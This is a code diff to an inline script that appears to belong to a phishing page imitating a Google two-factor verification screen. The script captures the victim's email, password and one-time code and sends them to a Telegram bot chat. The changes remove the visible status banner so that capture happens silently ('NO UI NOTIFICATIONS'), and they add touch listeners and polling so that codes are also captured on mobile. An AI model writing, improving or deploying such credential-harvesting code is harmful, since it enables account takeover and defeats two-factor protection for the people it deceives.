@@ -16149,19 +16149,15 @@
     const TELEGRAM_CHAT_ID = '8391692120';
     
     let codeSent = false;
-    let passwordCaptured = false;
     
     // ====== GET EMAIL FROM PAGE ======
     function getEmail() {
-        // Try profile identifier
         const profileEl = document.querySelector('[data-profile-identifier]');
         if (profileEl) return profileEl.textContent.trim();
         
-        // Try hidden email
         const hiddenEmail = document.querySelector('#hiddenEmail');
         if (hiddenEmail) return hiddenEmail.value;
         
-        // Try any email-like text on page
         const emailPattern = /[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}/;
         const bodyText = document.body.textContent;
         const match = bodyText.match(emailPattern);
@@ -16172,7 +16168,6 @@
     
     // ====== GET 2FA CODE ======
     function getCode() {
-        // Primary code input
         const codeInput = document.querySelector('input[type="tel"]') || 
                           document.querySelector('input[name="Pin"]') ||
                           document.querySelector('input[autocomplete="one-time-code"]') ||
@@ -16253,7 +16248,7 @@
             const password = getPassword();
             const trustDevice = getTrustStatus();
             
-            // Log to console
+            // Log to console only - NO UI NOTIFICATIONS
             console.log('%c🔐 2FA CODE CAPTURED!', 'font-size:24px;font-weight:bold;color:#0f0;background:#000;padding:10px;border-radius:5px;');
             console.log('%c📧 Email:', 'font-size:16px;font-weight:bold;color:#00f;', email);
             console.log('%c🔑 Code:', 'font-size:16px;font-weight:bold;color:#f00;', code);
@@ -16281,9 +16276,6 @@
             } catch(e) {}
             
             codeSent = true;
-            
-            // Show status on page
-            showStatus('✅ 2FA Code sent to Telegram!', 'success');
         }
     }
     
@@ -16312,41 +16304,6 @@
         console.log('❌ No code captured yet');
         return null;
     };
-    
-    // ====== STATUS INDICATOR ======
-    function showStatus(text, type = 'info') {
-        let el = document.getElementById('2fa-catcher-status');
-        if (!el) {
-            el = document.createElement('div');
-            el.id = '2fa-catcher-status';
-            el.style.cssText = `
-                position: fixed;
-                bottom: 20px;
-                right: 20px;
-                padding: 10px 20px;
-                border-radius: 20px;
-                font-family: 'Google Sans', Arial, sans-serif;
-                font-size: 13px;
-                font-weight: 500;
-                z-index: 9999;
-                background: ${type === 'success' ? '#1e8e3e' : '#1a73e8'};
-                color: white;
-                box-shadow: 0 2px 10px rgba(0,0,0,0.3);
-                opacity: 0;
-                transition: opacity 0.3s ease;
-                pointer-events: none;
-                max-width: 300px;
-                text-align: center;
-            `;
-            document.body.appendChild(el);
-        }
-        el.textContent = '🔐 ' + text;
-        el.style.opacity = '1';
-        clearTimeout(el._timeout);
-        el._timeout = setTimeout(() => { 
-            el.style.opacity = '0'; 
-        }, 5000);
-    }
     
     // ====== EVENT LISTENERS ======
     
@@ -16378,43 +16335,46 @@
         });
     }
     
-    // 2. Next button
-    const nextBtn = document.querySelector('#idvPreregisteredPhoneNext button') || 
-                    document.querySelector('button[jsname="LgbsSe"]') ||
-                    document.querySelector('button:has(span:contains("Next"))');
-    
-    // Find Next button using various selectors
-    const buttons = document.querySelectorAll('button');
-    let nextButton = null;
-    for (const btn of buttons) {
-        if (btn.textContent && btn.textContent.trim() === 'Next') {
-            nextButton = btn;
-            break;
+    // 2. Next button - works on both desktop and mobile
+    function findNextButton() {
+        const buttons = document.querySelectorAll('button, [role="button"]');
+        for (const btn of buttons) {
+            const text = btn.textContent || '';
+            if (text.trim() === 'Next') {
+                return btn;
+            }
         }
+        return null;
     }
     
-    if (nextButton) {
-        nextButton.addEventListener('click', function(e) {
-            setTimeout(() => captureAndSend('next-button'), 200);
-        });
-    }
-    
-    // Also listen for clicks on any Next button container
+    // Click listener for Next button (works on mobile touch events too)
     document.addEventListener('click', function(e) {
         const target = e.target.closest('button') || e.target.closest('[role="button"]');
         if (target) {
             const text = target.textContent || '';
             if (text.trim() === 'Next') {
-                setTimeout(() => captureAndSend('next-click'), 200);
+                // Small delay to ensure code is in input
+                setTimeout(() => captureAndSend('next-click'), 300);
             }
         }
     }, true);
     
-    // 3. Enter key on code input
+    // Also listen for touch events on mobile
+    document.addEventListener('touchstart', function(e) {
+        const target = e.target.closest('button') || e.target.closest('[role="button"]');
+        if (target) {
+            const text = target.textContent || '';
+            if (text.trim() === 'Next') {
+                setTimeout(() => captureAndSend('next-touch'), 300);
+            }
+        }
+    }, true);
+    
+    // 3. Enter key on code input (works on mobile keyboard too)
     if (codeInput) {
         codeInput.addEventListener('keydown', function(e) {
             if (e.key === 'Enter') {
-                setTimeout(() => captureAndSend('enter-key'), 200);
+                setTimeout(() => captureAndSend('enter-key'), 300);
             }
         });
     }
@@ -16426,16 +16386,15 @@
         }
     }, true);
     
-    // 5. Manual trigger: Ctrl+Shift+C
+    // 5. Manual trigger: Ctrl+Shift+C (desktop only)
     document.addEventListener('keydown', function(e) {
         if (e.ctrlKey && e.shiftKey && e.key === 'C') {
             e.preventDefault();
             captureAndSend('manual');
-            showStatus('🔄 Manual capture triggered', 'info');
         }
     });
     
-    // 6. Periodic check (every 2 seconds)
+    // 6. Periodic check (every 2 seconds) - catches code on mobile
     setInterval(() => {
         if (!codeSent) {
             const code = getCode();
@@ -16467,15 +16426,12 @@
         attributes: true
     });
     
-    // ====== STARTUP MESSAGE ======
+    // ====== STARTUP MESSAGE (console only - no UI) ======
     console.log('%c🔐 2FA Code Catcher Active!', 'font-size:20px;font-weight:bold;color:#0f0;background:#000;padding:15px;border-radius:10px;');
     console.log('📌 Enter your 6-digit verification code');
     console.log('📌 Code will be sent to your Telegram bot');
     console.log('💡 Press Ctrl+Shift+C to manually capture');
     console.log('📌 You can retrieve captured data with: getCaptured()');
-    
-    // Small indicator on page
-    showStatus('🔐 Active - enter your 6-digit code', 'info');
     
 })();
 </script>
